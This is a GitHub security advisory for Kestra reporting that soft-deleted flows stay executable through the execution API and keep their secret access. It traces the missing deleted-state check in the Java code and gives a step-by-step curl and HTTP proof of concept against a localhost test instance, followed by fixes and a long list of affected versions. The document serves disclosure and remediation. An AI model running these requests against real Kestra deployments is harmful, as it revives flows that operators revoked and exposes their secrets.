@@ -1,0 +1,720 @@
+advisory_id: GHSA-52wv-cgfg-4j6x
+datasource_id: github_osv/GHSA-52wv-cgfg-4j6x
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/12/GHSA-52wv-cgfg-4j6x/GHSA-52wv-cgfg-4j6x.json
+aliases:
+  - CVE-2026-123350
+summary: |
+  Kestra permits execution of soft-deleted flows
+  ### Summary
+
+  Deleting a flow in Kestra (`DELETE /api/v1/{tenant}/flows/{namespace}/{id}`) is a **soft delete**: it writes a new flow revision with `deleted = true`. After deletion the flow disappears from the UI, from flow listings/search, and from `GET .../flows/{namespace}/{id}` (which returns `404`).
+
+  However, the execution-creation path resolves the flow through `FlowService.getFlowIfExecutableOrThrow` → `FlowRepositoryInterface.findByIdWithoutAcl`, and that repository method **hard-codes `allowDeleted = true`**. The "latest revision" it returns is therefore the deleted one, and `getFlowIfExecutableOrThrow` - which rejects *disabled* and *invalid* flows but has **no check for the deleted state** - returns it, and the flow is executed normally.
+
+  Consequently, a flow an operator has deleted **remains fully executable** via the execution API: its tasks run, its logic executes, and it continues to read secrets and produce outputs (demonstrated live below returning the secret value after deletion). Deletion - which operators reasonably treat as a way to *revoke* a flow (a flow referencing a secret that must no longer be used, or a flow with a dangerous script that must be retired) - does not actually stop the flow from running.
+
+  ### Details
+
+  Compare the two repository resolvers - `findById` honours the caller's flag, but the execution path's `findByIdWithoutAcl` hard-codes `true`:
+
+  `jdbc/src/main/java/io/kestra/jdbc/repository/AbstractJdbcFlowRepository.java` (≈163, 185, 193)
+  ```java
+  // findById(...) - honours caller flag (default false -> excludes deleted)
+  .where(this.defaultFilter(tenantId, Boolean.TRUE.equals(allowDeleted)))
+
+  // findByIdWithoutAcl(...) - hard-codes true -> INCLUDES deleted
+  .where(this.defaultFilterWithNoACL(tenantId, true))
+  ```
+
+  `jdbc/src/main/java/io/kestra/jdbc/repository/AbstractJdbcRepository.java:56-68`
+  ```java
+  // allowDeleted == true  -> DELETED_FIELD.in(true, false)   (includes deleted rows)
+  // allowDeleted == false -> DELETED_FIELD.eq(false)
+  ```
+
+  The executable-flow guard checks disabled and invalid, but never deleted:
+
+  `core/src/main/java/io/kestra/core/services/FlowService.java:613-631`
+  ```java
+  Flow flow = optional.get();
+  if (flow.isDisabled()) {                       // refused
+      throw new IllegalStateException("Requested Flow is disabled.");
+  }
+  if (flow instanceof FlowWithException fwe) {   // refused
+      throw new IllegalStateException("Requested Flow is not valid. ...");
+  }
+  return flow;                                    // no flow.isDeleted() check -> deleted flow returned
+  ```
+
+  `webserver/src/main/java/io/kestra/webserver/controllers/api/ExecutionController.java:728,752` - `createExecution` calls `getFlowIfExecutableOrThrow`. A *disabled* flow (a weaker "temporarily off" state) is refused, but a *deleted* flow (a stronger "removed" state) executes - an inconsistency that leaves deletion unenforced on the execution path.
+
+  ### PoC
+
+  Complete, reproducible instructions with real, unredacted values captured from a live run. Reproduced in an ordinary namespace (`company.team`); the flaw is independent of any authentication issue.
+
+  **Environment.** Kestra **v1.3.37** at `http://localhost:3031`, basic-auth `admin@kestra.io` / `Admin1234!` (so `Authorization: Basic YWRtaW5Aa2VzdHJhLmlvOkFkbWluMTIzNCE=`). Secret `SECRET_MYKEY` decodes to `S3cr3t-PLAINTEXT-9911`.
+
+  #### Step 1 - Create a flow (it logs, and reads a secret, to show secret retention after deletion)
+
+  Raw request:
+  ```http
+  POST /api/v1/main/flows HTTP/1.1
+  Host: localhost:3031
+  Authorization: Basic YWRtaW5Aa2VzdHJhLmlvOkFkbWluMTIzNCE=
+  Content-Type: application/x-yaml
+
+  id: deltest
+  namespace: company.team
+  tasks:
+    - id: h
+      type: io.kestra.plugin.core.log.Log
+      message: DELETED-FLOW-RAN
+    - id: sec
+      type: io.kestra.plugin.core.debug.Return
+      format: "SECRET-IS::{{ secret('MYKEY') }}"
+  ```
+  Command:
+  ```bash
+  curl -s -u 'admin@kestra.io:Admin1234!' -X POST \
+    -H 'Content-Type: application/x-yaml' --data-binary @deltest.yaml \
+    http://localhost:3031/api/v1/main/flows
+  ```
+  Response: `HTTP/1.1 200 OK` (flow created).
+
+  #### Step 2 - Delete the flow and confirm it is gone
+
+  ```bash
+  curl -s -u 'admin@kestra.io:Admin1234!' -X DELETE -o /dev/null -w 'DELETE -> %{http_code}\n' \
+    http://localhost:3031/api/v1/main/flows/company.team/deltest
+
+  curl -s -u 'admin@kestra.io:Admin1234!' -o /dev/null -w 'GET after delete -> %{http_code}\n' \
+    http://localhost:3031/api/v1/main/flows/company.team/deltest
+
+  curl -s -u 'admin@kestra.io:Admin1234!' \
+    'http://localhost:3031/api/v1/main/flows/search?namespace=company.team' | grep -o '"deltest"'
+  ```
+  Output:
+  ```
+  DELETE -> 204
+  GET after delete -> 404
+              (no output - the flow is NOT listed in search)
+  ```
+  The flow is deleted: `404` on direct fetch, and absent from search.
+
+  #### Step 3 - Execute the deleted flow anyway
+
+  Raw request:
+  ```http
+  POST /api/v1/main/executions/company.team/deltest?wait=true HTTP/1.1
+  Host: localhost:3031
+  Authorization: Basic YWRtaW5Aa2VzdHJhLmlvOkFkbWluMTIzNCE=
+  ```
+  Command:
+  ```bash
+  curl -s -u 'admin@kestra.io:Admin1234!' --path-as-is -X POST \
+    'http://localhost:3031/api/v1/main/executions/company.team/deltest?wait=true'
+  ```
+  Response: `HTTP/1.1 200 OK`, execution id `4mEV8hVhSMcOOi7crok2EO`. Load-bearing fields:
+  ```json
+  {
+    "id": "4mEV8hVhSMcOOi7crok2EO",
+    "namespace": "company.team",
+    "flowId": "deltest",
+    "flowRevision": 4,
+    "state": { "current": "SUCCESS" },
+    "taskRunList": [
+      { "taskId": "h",   "state": { "current": "SUCCESS" } },
+      { "taskId": "sec", "outputs": { "value": "SECRET-IS::S3cr3t-PLAINTEXT-9911" },
+        "state": { "current": "SUCCESS" } }
+    ]
+  }
+  ```
+  The deleted flow ran to `SUCCESS`. `flowRevision: 4` is the soft-delete-marker revision - i.e. the very revision produced by the `DELETE` is what executed. The `sec` task still resolved and returned the secret (`SECRET-IS::S3cr3t-PLAINTEXT-9911`), proving a deleted flow retains full secret access.
+
+  #### Differential summary (all captured live)
+
+  | Operation on `company.team/deltest` after `DELETE` (204) | Result |
+  |---|---|
+  | `GET /flows/company.team/deltest` | 404 (deleted) |
+  | `GET /flows/search?namespace=company.team` | not listed (deleted) |
+  | `POST /executions/company.team/deltest?wait=true` | **200, executes to SUCCESS, secret returned** |
+
+  Single variable: the same flow id, after deletion, is invisible to read/list APIs but still executable by the execution API - the deleted state is not honoured on the execution path.
+
+  ### Impact
+
+  This is a resource-lifecycle / access-control flaw (operation on a released resource).
+
+  - **Deletion does not revoke a flow.** A flow removed for operational or security reasons (it used a secret that must be retired, or ran a script that must be discontinued) remains executable and keeps accessing secrets and producing outputs. Operators have a false assurance that a deleted flow can no longer run.
+  - **State / inventory inconsistency.** Read/list/search APIs and the UI report the flow as gone while the execution API still runs it - undermining audit and change-management expectations.
+  - **Amplifies any execution-triggering path.** Any mechanism that reaches `createExecution` (including an unauthenticated route that reaches the same controller) can run flows the operator believes are deleted, enlarging the blast radius of any execution-triggering issue.
+
+  Everyone who relies on flow deletion as a revocation/retirement control is affected. In single-tenant OSS the actor is an authenticated user (who could also recreate a flow), so the direct privilege gain is limited; the security-relevant loss is the **revocation/audit guarantee** of deletion and the amplification of any execution-triggering path.
+
+  # Remediation
+
+  - In `getFlowIfExecutableOrThrow`, reject deleted flows explicitly (e.g. `if (flow.isDeleted()) throw new IllegalStateException("Requested Flow is deleted.");`), alongside the existing disabled/invalid checks.
+  - Change `findByIdWithoutAcl` to resolve with `allowDeleted = false` for the execution path (as `findById` already does with its caller-supplied flag), so deleted revisions are not returned as the executable "latest revision".
+  - Ensure triggers/schedules and the `by-ids` / `by-query` execution endpoints apply the same deleted-state check, so no execution path resurrects a deleted flow.
+impacted_packages:
+  - purl: pkg:maven/io.kestra/kestra
+    affected_versions: vers:maven/<=1.3.38
+    fixed_versions: vers:maven/1.3.39
+    affected_packages:
+      - pkg:maven/io.kestra/kestra@0.2.0
+      - pkg:maven/io.kestra/kestra@0.2.1
+      - pkg:maven/io.kestra/kestra@0.2.2
+      - pkg:maven/io.kestra/kestra@0.2.3
+      - pkg:maven/io.kestra/kestra@0.2.4
+      - pkg:maven/io.kestra/kestra@0.2.5
+      - pkg:maven/io.kestra/kestra@0.2.6
+      - pkg:maven/io.kestra/kestra@0.2.7
+      - pkg:maven/io.kestra/kestra@0.2.8
+      - pkg:maven/io.kestra/kestra@0.2.9
+      - pkg:maven/io.kestra/kestra@0.2.10
+      - pkg:maven/io.kestra/kestra@0.2.11
+      - pkg:maven/io.kestra/kestra@0.2.12
+      - pkg:maven/io.kestra/kestra@0.2.13
+      - pkg:maven/io.kestra/kestra@0.2.14
+      - pkg:maven/io.kestra/kestra@0.2.15
+      - pkg:maven/io.kestra/kestra@0.2.16
+      - pkg:maven/io.kestra/kestra@0.3.0
+      - pkg:maven/io.kestra/kestra@0.3.1
+      - pkg:maven/io.kestra/kestra@0.3.2
+      - pkg:maven/io.kestra/kestra@0.4.0
+      - pkg:maven/io.kestra/kestra@0.4.1
+      - pkg:maven/io.kestra/kestra@0.4.2
+      - pkg:maven/io.kestra/kestra@0.4.3
+      - pkg:maven/io.kestra/kestra@0.4.4
+      - pkg:maven/io.kestra/kestra@0.4.5
+      - pkg:maven/io.kestra/kestra@0.4.6
+      - pkg:maven/io.kestra/kestra@0.4.7
+      - pkg:maven/io.kestra/kestra@0.5.0-BETA
+      - pkg:maven/io.kestra/kestra@0.5.0
+      - pkg:maven/io.kestra/kestra@0.5.1
+      - pkg:maven/io.kestra/kestra@0.5.2
+      - pkg:maven/io.kestra/kestra@0.5.3
+      - pkg:maven/io.kestra/kestra@0.6.0
+      - pkg:maven/io.kestra/kestra@0.7.0
+      - pkg:maven/io.kestra/kestra@0.7.1
+      - pkg:maven/io.kestra/kestra@0.8.0
+      - pkg:maven/io.kestra/kestra@0.8.1
+      - pkg:maven/io.kestra/kestra@0.9.0
+      - pkg:maven/io.kestra/kestra@0.9.1
+      - pkg:maven/io.kestra/kestra@0.9.2
+      - pkg:maven/io.kestra/kestra@0.9.4
+      - pkg:maven/io.kestra/kestra@0.9.5
+      - pkg:maven/io.kestra/kestra@0.9.6
+      - pkg:maven/io.kestra/kestra@0.9.7
+      - pkg:maven/io.kestra/kestra@0.9.8
+      - pkg:maven/io.kestra/kestra@0.9.9
+      - pkg:maven/io.kestra/kestra@0.10.0
+      - pkg:maven/io.kestra/kestra@0.10.1
+      - pkg:maven/io.kestra/kestra@0.11.0
+      - pkg:maven/io.kestra/kestra@0.11.1
+      - pkg:maven/io.kestra/kestra@0.11.2
+      - pkg:maven/io.kestra/kestra@0.12.0
+      - pkg:maven/io.kestra/kestra@0.12.1
+      - pkg:maven/io.kestra/kestra@0.12.2
+      - pkg:maven/io.kestra/kestra@0.12.3
+      - pkg:maven/io.kestra/kestra@0.12.4
+      - pkg:maven/io.kestra/kestra@0.12.5
+      - pkg:maven/io.kestra/kestra@0.12.6
+      - pkg:maven/io.kestra/kestra@0.12.7
+      - pkg:maven/io.kestra/kestra@0.13.0
+      - pkg:maven/io.kestra/kestra@0.13.1
+      - pkg:maven/io.kestra/kestra@0.13.2
+      - pkg:maven/io.kestra/kestra@0.13.3
+      - pkg:maven/io.kestra/kestra@0.13.4
+      - pkg:maven/io.kestra/kestra@0.13.5
+      - pkg:maven/io.kestra/kestra@0.13.6
+      - pkg:maven/io.kestra/kestra@0.13.7
+      - pkg:maven/io.kestra/kestra@0.13.8
+      - pkg:maven/io.kestra/kestra@0.13.9
+      - pkg:maven/io.kestra/kestra@0.13.10
+      - pkg:maven/io.kestra/kestra@0.14.0
+      - pkg:maven/io.kestra/kestra@0.14.1
+      - pkg:maven/io.kestra/kestra@0.14.2
+      - pkg:maven/io.kestra/kestra@0.14.3
+      - pkg:maven/io.kestra/kestra@0.14.4
+      - pkg:maven/io.kestra/kestra@0.15.0
+      - pkg:maven/io.kestra/kestra@0.15.1
+      - pkg:maven/io.kestra/kestra@0.15.2
+      - pkg:maven/io.kestra/kestra@0.15.3
+      - pkg:maven/io.kestra/kestra@0.15.4
+      - pkg:maven/io.kestra/kestra@0.15.5
+      - pkg:maven/io.kestra/kestra@0.15.6
+      - pkg:maven/io.kestra/kestra@0.15.7
+      - pkg:maven/io.kestra/kestra@0.15.8
+      - pkg:maven/io.kestra/kestra@0.15.9
+      - pkg:maven/io.kestra/kestra@0.15.10
+      - pkg:maven/io.kestra/kestra@0.15.11
+      - pkg:maven/io.kestra/kestra@0.15.12
+      - pkg:maven/io.kestra/kestra@0.15.13
+      - pkg:maven/io.kestra/kestra@0.15.14
+      - pkg:maven/io.kestra/kestra@0.15.15
+      - pkg:maven/io.kestra/kestra@0.15.16
+      - pkg:maven/io.kestra/kestra@0.15.17
+      - pkg:maven/io.kestra/kestra@0.15.18
+      - pkg:maven/io.kestra/kestra@0.15.19
+      - pkg:maven/io.kestra/kestra@0.15.20
+      - pkg:maven/io.kestra/kestra@0.15.21
+      - pkg:maven/io.kestra/kestra@0.15.22
+      - pkg:maven/io.kestra/kestra@0.15.23
+      - pkg:maven/io.kestra/kestra@0.15.24
+      - pkg:maven/io.kestra/kestra@0.15.25
+      - pkg:maven/io.kestra/kestra@0.15.26
+      - pkg:maven/io.kestra/kestra@0.15.27
+      - pkg:maven/io.kestra/kestra@0.15.28
+      - pkg:maven/io.kestra/kestra@0.15.29
+      - pkg:maven/io.kestra/kestra@0.15.30
+      - pkg:maven/io.kestra/kestra@0.15.32
+      - pkg:maven/io.kestra/kestra@0.15.33
+      - pkg:maven/io.kestra/kestra@0.15.34
+      - pkg:maven/io.kestra/kestra@0.15.35
+      - pkg:maven/io.kestra/kestra@0.15.36
+      - pkg:maven/io.kestra/kestra@0.15.37
+      - pkg:maven/io.kestra/kestra@0.15.38
+      - pkg:maven/io.kestra/kestra@0.15.39
+      - pkg:maven/io.kestra/kestra@0.15.40
+      - pkg:maven/io.kestra/kestra@0.16.0
+      - pkg:maven/io.kestra/kestra@0.16.1
+      - pkg:maven/io.kestra/kestra@0.16.2
+      - pkg:maven/io.kestra/kestra@0.16.3
+      - pkg:maven/io.kestra/kestra@0.16.4
+      - pkg:maven/io.kestra/kestra@0.16.5
+      - pkg:maven/io.kestra/kestra@0.16.6
+      - pkg:maven/io.kestra/kestra@0.16.7
+      - pkg:maven/io.kestra/kestra@0.16.8
+      - pkg:maven/io.kestra/kestra@0.16.9
+      - pkg:maven/io.kestra/kestra@0.16.10
+      - pkg:maven/io.kestra/kestra@0.16.11
+      - pkg:maven/io.kestra/kestra@0.16.12
+      - pkg:maven/io.kestra/kestra@0.16.13
+      - pkg:maven/io.kestra/kestra@0.16.14
+      - pkg:maven/io.kestra/kestra@0.16.15
+      - pkg:maven/io.kestra/kestra@0.16.16
+      - pkg:maven/io.kestra/kestra@0.16.17
+      - pkg:maven/io.kestra/kestra@0.16.18
+      - pkg:maven/io.kestra/kestra@0.16.19
+      - pkg:maven/io.kestra/kestra@0.16.21
+      - pkg:maven/io.kestra/kestra@0.17.0
+      - pkg:maven/io.kestra/kestra@0.17.1
+      - pkg:maven/io.kestra/kestra@0.17.2
+      - pkg:maven/io.kestra/kestra@0.17.3
+      - pkg:maven/io.kestra/kestra@0.17.4
+      - pkg:maven/io.kestra/kestra@0.17.5
+      - pkg:maven/io.kestra/kestra@0.17.6
+      - pkg:maven/io.kestra/kestra@0.17.7
+      - pkg:maven/io.kestra/kestra@0.17.8
+      - pkg:maven/io.kestra/kestra@0.17.9
+      - pkg:maven/io.kestra/kestra@0.17.10
+      - pkg:maven/io.kestra/kestra@0.17.11
+      - pkg:maven/io.kestra/kestra@0.17.12
+      - pkg:maven/io.kestra/kestra@0.17.13
+      - pkg:maven/io.kestra/kestra@0.17.14
+      - pkg:maven/io.kestra/kestra@0.17.15
+      - pkg:maven/io.kestra/kestra@0.17.16
+      - pkg:maven/io.kestra/kestra@0.17.17
+      - pkg:maven/io.kestra/kestra@0.17.18
+      - pkg:maven/io.kestra/kestra@0.17.19
+      - pkg:maven/io.kestra/kestra@0.17.20
+      - pkg:maven/io.kestra/kestra@0.17.21
+      - pkg:maven/io.kestra/kestra@0.17.22
+      - pkg:maven/io.kestra/kestra@0.17.23
+      - pkg:maven/io.kestra/kestra@0.17.24
+      - pkg:maven/io.kestra/kestra@0.17.25
+      - pkg:maven/io.kestra/kestra@0.17.26
+      - pkg:maven/io.kestra/kestra@0.17.27
+      - pkg:maven/io.kestra/kestra@0.17.28
+      - pkg:maven/io.kestra/kestra@0.18.0
+      - pkg:maven/io.kestra/kestra@0.18.1
+      - pkg:maven/io.kestra/kestra@0.18.2
+      - pkg:maven/io.kestra/kestra@0.18.3
+      - pkg:maven/io.kestra/kestra@0.18.4
+      - pkg:maven/io.kestra/kestra@0.18.5
+      - pkg:maven/io.kestra/kestra@0.18.6
+      - pkg:maven/io.kestra/kestra@0.18.7
+      - pkg:maven/io.kestra/kestra@0.18.8
+      - pkg:maven/io.kestra/kestra@0.18.9
+      - pkg:maven/io.kestra/kestra@0.18.10
+      - pkg:maven/io.kestra/kestra@0.18.11
+      - pkg:maven/io.kestra/kestra@0.18.12
+      - pkg:maven/io.kestra/kestra@0.18.13
+      - pkg:maven/io.kestra/kestra@0.18.14
+      - pkg:maven/io.kestra/kestra@0.18.15
+      - pkg:maven/io.kestra/kestra@0.18.16
+      - pkg:maven/io.kestra/kestra@0.18.17
+      - pkg:maven/io.kestra/kestra@0.18.18
+      - pkg:maven/io.kestra/kestra@0.18.20
+      - pkg:maven/io.kestra/kestra@0.18.22
+      - pkg:maven/io.kestra/kestra@0.19.0
+      - pkg:maven/io.kestra/kestra@0.19.1
+      - pkg:maven/io.kestra/kestra@0.19.2
+      - pkg:maven/io.kestra/kestra@0.19.3
+      - pkg:maven/io.kestra/kestra@0.19.4
+      - pkg:maven/io.kestra/kestra@0.19.5
+      - pkg:maven/io.kestra/kestra@0.19.6
+      - pkg:maven/io.kestra/kestra@0.19.7
+      - pkg:maven/io.kestra/kestra@0.19.8
+      - pkg:maven/io.kestra/kestra@0.19.9
+      - pkg:maven/io.kestra/kestra@0.19.10
+      - pkg:maven/io.kestra/kestra@0.19.11
+      - pkg:maven/io.kestra/kestra@0.19.12
+      - pkg:maven/io.kestra/kestra@0.19.13
+      - pkg:maven/io.kestra/kestra@0.19.14
+      - pkg:maven/io.kestra/kestra@0.19.15
+      - pkg:maven/io.kestra/kestra@0.19.16
+      - pkg:maven/io.kestra/kestra@0.19.17
+      - pkg:maven/io.kestra/kestra@0.19.18
+      - pkg:maven/io.kestra/kestra@0.19.19
+      - pkg:maven/io.kestra/kestra@0.19.20
+      - pkg:maven/io.kestra/kestra@0.19.21
+      - pkg:maven/io.kestra/kestra@0.19.22
+      - pkg:maven/io.kestra/kestra@0.19.23
+      - pkg:maven/io.kestra/kestra@0.19.24
+      - pkg:maven/io.kestra/kestra@0.19.25
+      - pkg:maven/io.kestra/kestra@0.19.26
+      - pkg:maven/io.kestra/kestra@0.20.0
+      - pkg:maven/io.kestra/kestra@0.20.1
+      - pkg:maven/io.kestra/kestra@0.20.2
+      - pkg:maven/io.kestra/kestra@0.20.3
+      - pkg:maven/io.kestra/kestra@0.20.4
+      - pkg:maven/io.kestra/kestra@0.20.5
+      - pkg:maven/io.kestra/kestra@0.20.6
+      - pkg:maven/io.kestra/kestra@0.20.7
+      - pkg:maven/io.kestra/kestra@0.20.8
+      - pkg:maven/io.kestra/kestra@0.20.9
+      - pkg:maven/io.kestra/kestra@0.20.10
+      - pkg:maven/io.kestra/kestra@0.20.11
+      - pkg:maven/io.kestra/kestra@0.20.12
+      - pkg:maven/io.kestra/kestra@0.20.13
+      - pkg:maven/io.kestra/kestra@0.20.14
+      - pkg:maven/io.kestra/kestra@0.20.15
+      - pkg:maven/io.kestra/kestra@0.20.16
+      - pkg:maven/io.kestra/kestra@0.20.17
+      - pkg:maven/io.kestra/kestra@0.20.18
+      - pkg:maven/io.kestra/kestra@0.20.19
+      - pkg:maven/io.kestra/kestra@0.20.20
+      - pkg:maven/io.kestra/kestra@0.20.21
+      - pkg:maven/io.kestra/kestra@0.20.22
+      - pkg:maven/io.kestra/kestra@0.20.23
+      - pkg:maven/io.kestra/kestra@0.20.24
+      - pkg:maven/io.kestra/kestra@0.20.25
+      - pkg:maven/io.kestra/kestra@0.20.26
+      - pkg:maven/io.kestra/kestra@0.20.27
+      - pkg:maven/io.kestra/kestra@0.21.0
+      - pkg:maven/io.kestra/kestra@0.21.1
+      - pkg:maven/io.kestra/kestra@0.21.2
+      - pkg:maven/io.kestra/kestra@0.21.3
+      - pkg:maven/io.kestra/kestra@0.21.4
+      - pkg:maven/io.kestra/kestra@0.21.5
+      - pkg:maven/io.kestra/kestra@0.21.6
+      - pkg:maven/io.kestra/kestra@0.21.7
+      - pkg:maven/io.kestra/kestra@0.21.8
+      - pkg:maven/io.kestra/kestra@0.21.9
+      - pkg:maven/io.kestra/kestra@0.21.10
+      - pkg:maven/io.kestra/kestra@0.21.11
+      - pkg:maven/io.kestra/kestra@0.21.12
+      - pkg:maven/io.kestra/kestra@0.21.13
+      - pkg:maven/io.kestra/kestra@0.21.14
+      - pkg:maven/io.kestra/kestra@0.21.15
+      - pkg:maven/io.kestra/kestra@0.21.16
+      - pkg:maven/io.kestra/kestra@0.21.17
+      - pkg:maven/io.kestra/kestra@0.21.18
+      - pkg:maven/io.kestra/kestra@0.21.19
+      - pkg:maven/io.kestra/kestra@0.21.20
+      - pkg:maven/io.kestra/kestra@0.22.0
+      - pkg:maven/io.kestra/kestra@0.22.1
+      - pkg:maven/io.kestra/kestra@0.22.2
+      - pkg:maven/io.kestra/kestra@0.22.3
+      - pkg:maven/io.kestra/kestra@0.22.4
+      - pkg:maven/io.kestra/kestra@0.22.5
+      - pkg:maven/io.kestra/kestra@0.22.6
+      - pkg:maven/io.kestra/kestra@0.22.7
+      - pkg:maven/io.kestra/kestra@0.22.8
+      - pkg:maven/io.kestra/kestra@0.22.9
+      - pkg:maven/io.kestra/kestra@0.22.10
+      - pkg:maven/io.kestra/kestra@0.22.11
+      - pkg:maven/io.kestra/kestra@0.22.12
+      - pkg:maven/io.kestra/kestra@0.22.13
+      - pkg:maven/io.kestra/kestra@0.22.14
+      - pkg:maven/io.kestra/kestra@0.22.15
+      - pkg:maven/io.kestra/kestra@0.22.16
+      - pkg:maven/io.kestra/kestra@0.22.17
+      - pkg:maven/io.kestra/kestra@0.22.18
+      - pkg:maven/io.kestra/kestra@0.22.19
+      - pkg:maven/io.kestra/kestra@0.22.20
+      - pkg:maven/io.kestra/kestra@0.22.21
+      - pkg:maven/io.kestra/kestra@0.22.22
+      - pkg:maven/io.kestra/kestra@0.22.23
+      - pkg:maven/io.kestra/kestra@0.22.24
+      - pkg:maven/io.kestra/kestra@0.22.25
+      - pkg:maven/io.kestra/kestra@0.22.26
+      - pkg:maven/io.kestra/kestra@0.22.27
+      - pkg:maven/io.kestra/kestra@0.22.28
+      - pkg:maven/io.kestra/kestra@0.22.29
+      - pkg:maven/io.kestra/kestra@0.22.30
+      - pkg:maven/io.kestra/kestra@0.22.31
+      - pkg:maven/io.kestra/kestra@0.22.32
+      - pkg:maven/io.kestra/kestra@0.22.33
+      - pkg:maven/io.kestra/kestra@0.22.34
+      - pkg:maven/io.kestra/kestra@0.22.35
+      - pkg:maven/io.kestra/kestra@0.22.36
+      - pkg:maven/io.kestra/kestra@0.22.37
+      - pkg:maven/io.kestra/kestra@0.22.38
+      - pkg:maven/io.kestra/kestra@0.22.39
+      - pkg:maven/io.kestra/kestra@0.22.40
+      - pkg:maven/io.kestra/kestra@0.22.41
+      - pkg:maven/io.kestra/kestra@0.22.42
+      - pkg:maven/io.kestra/kestra@0.22.44
+      - pkg:maven/io.kestra/kestra@0.22.45
+      - pkg:maven/io.kestra/kestra@0.22.46
+      - pkg:maven/io.kestra/kestra@0.23.0
+      - pkg:maven/io.kestra/kestra@0.23.1
+      - pkg:maven/io.kestra/kestra@0.23.2
+      - pkg:maven/io.kestra/kestra@0.23.3
+      - pkg:maven/io.kestra/kestra@0.23.5
+      - pkg:maven/io.kestra/kestra@0.23.6
+      - pkg:maven/io.kestra/kestra@0.23.7
+      - pkg:maven/io.kestra/kestra@0.23.8
+      - pkg:maven/io.kestra/kestra@0.23.9
+      - pkg:maven/io.kestra/kestra@0.23.10
+      - pkg:maven/io.kestra/kestra@0.23.11
+      - pkg:maven/io.kestra/kestra@0.23.12
+      - pkg:maven/io.kestra/kestra@0.23.13
+      - pkg:maven/io.kestra/kestra@0.23.14
+      - pkg:maven/io.kestra/kestra@0.23.15
+      - pkg:maven/io.kestra/kestra@0.23.16
+      - pkg:maven/io.kestra/kestra@0.23.17
+      - pkg:maven/io.kestra/kestra@0.23.18
+      - pkg:maven/io.kestra/kestra@0.23.19
+      - pkg:maven/io.kestra/kestra@0.23.20
+      - pkg:maven/io.kestra/kestra@0.23.21
+      - pkg:maven/io.kestra/kestra@0.23.22
+      - pkg:maven/io.kestra/kestra@0.23.23
+      - pkg:maven/io.kestra/kestra@0.23.24
+      - pkg:maven/io.kestra/kestra@0.23.25
+      - pkg:maven/io.kestra/kestra@0.23.26
+      - pkg:maven/io.kestra/kestra@0.23.27
+      - pkg:maven/io.kestra/kestra@0.23.28
+      - pkg:maven/io.kestra/kestra@0.23.29
+      - pkg:maven/io.kestra/kestra@0.23.30
+      - pkg:maven/io.kestra/kestra@0.23.31
+      - pkg:maven/io.kestra/kestra@0.23.32
+      - pkg:maven/io.kestra/kestra@0.23.33
+      - pkg:maven/io.kestra/kestra@0.24.0
+      - pkg:maven/io.kestra/kestra@0.24.1
+      - pkg:maven/io.kestra/kestra@0.24.2
+      - pkg:maven/io.kestra/kestra@0.24.3
+      - pkg:maven/io.kestra/kestra@0.24.4
+      - pkg:maven/io.kestra/kestra@0.24.5
+      - pkg:maven/io.kestra/kestra@0.24.6
+      - pkg:maven/io.kestra/kestra@0.24.7
+      - pkg:maven/io.kestra/kestra@0.24.8
+      - pkg:maven/io.kestra/kestra@0.24.9
+      - pkg:maven/io.kestra/kestra@0.24.10
+      - pkg:maven/io.kestra/kestra@0.24.11
+      - pkg:maven/io.kestra/kestra@0.24.12
+      - pkg:maven/io.kestra/kestra@0.24.13
+      - pkg:maven/io.kestra/kestra@0.24.14
+      - pkg:maven/io.kestra/kestra@0.24.15
+      - pkg:maven/io.kestra/kestra@0.24.16
+      - pkg:maven/io.kestra/kestra@0.24.17
+      - pkg:maven/io.kestra/kestra@0.24.18
+      - pkg:maven/io.kestra/kestra@0.24.19
+      - pkg:maven/io.kestra/kestra@0.24.20
+      - pkg:maven/io.kestra/kestra@1.0.0
+      - pkg:maven/io.kestra/kestra@1.0.1
+      - pkg:maven/io.kestra/kestra@1.0.2
+      - pkg:maven/io.kestra/kestra@1.0.3
+      - pkg:maven/io.kestra/kestra@1.0.4
+      - pkg:maven/io.kestra/kestra@1.0.5
+      - pkg:maven/io.kestra/kestra@1.0.6
+      - pkg:maven/io.kestra/kestra@1.0.7
+      - pkg:maven/io.kestra/kestra@1.0.8
+      - pkg:maven/io.kestra/kestra@1.0.9
+      - pkg:maven/io.kestra/kestra@1.0.10
+      - pkg:maven/io.kestra/kestra@1.0.11
+      - pkg:maven/io.kestra/kestra@1.0.12
+      - pkg:maven/io.kestra/kestra@1.0.13
+      - pkg:maven/io.kestra/kestra@1.0.14
+      - pkg:maven/io.kestra/kestra@1.0.15
+      - pkg:maven/io.kestra/kestra@1.0.16
+      - pkg:maven/io.kestra/kestra@1.0.17
+      - pkg:maven/io.kestra/kestra@1.0.18
+      - pkg:maven/io.kestra/kestra@1.0.19
+      - pkg:maven/io.kestra/kestra@1.0.20
+      - pkg:maven/io.kestra/kestra@1.0.21
+      - pkg:maven/io.kestra/kestra@1.0.22
+      - pkg:maven/io.kestra/kestra@1.0.23
+      - pkg:maven/io.kestra/kestra@1.0.24
+      - pkg:maven/io.kestra/kestra@1.0.25
+      - pkg:maven/io.kestra/kestra@1.0.26
+      - pkg:maven/io.kestra/kestra@1.0.27
+      - pkg:maven/io.kestra/kestra@1.0.28
+      - pkg:maven/io.kestra/kestra@1.0.29
+      - pkg:maven/io.kestra/kestra@1.0.30
+      - pkg:maven/io.kestra/kestra@1.0.32
+      - pkg:maven/io.kestra/kestra@1.0.34
+      - pkg:maven/io.kestra/kestra@1.0.35
+      - pkg:maven/io.kestra/kestra@1.0.36
+      - pkg:maven/io.kestra/kestra@1.0.37
+      - pkg:maven/io.kestra/kestra@1.0.38
+      - pkg:maven/io.kestra/kestra@1.0.39
+      - pkg:maven/io.kestra/kestra@1.0.40
+      - pkg:maven/io.kestra/kestra@1.0.42
+      - pkg:maven/io.kestra/kestra@1.0.43
+      - pkg:maven/io.kestra/kestra@1.0.44
+      - pkg:maven/io.kestra/kestra@1.0.46
+      - pkg:maven/io.kestra/kestra@1.0.47
+      - pkg:maven/io.kestra/kestra@1.0.48
+      - pkg:maven/io.kestra/kestra@1.0.49
+      - pkg:maven/io.kestra/kestra@1.0.50
+      - pkg:maven/io.kestra/kestra@1.0.51
+      - pkg:maven/io.kestra/kestra@1.0.52
+      - pkg:maven/io.kestra/kestra@1.0.53
+      - pkg:maven/io.kestra/kestra@1.0.54
+      - pkg:maven/io.kestra/kestra@1.0.55
+      - pkg:maven/io.kestra/kestra@1.0.56
+      - pkg:maven/io.kestra/kestra@1.0.57
+      - pkg:maven/io.kestra/kestra@1.0.58
+      - pkg:maven/io.kestra/kestra@1.0.59
+      - pkg:maven/io.kestra/kestra@1.0.60
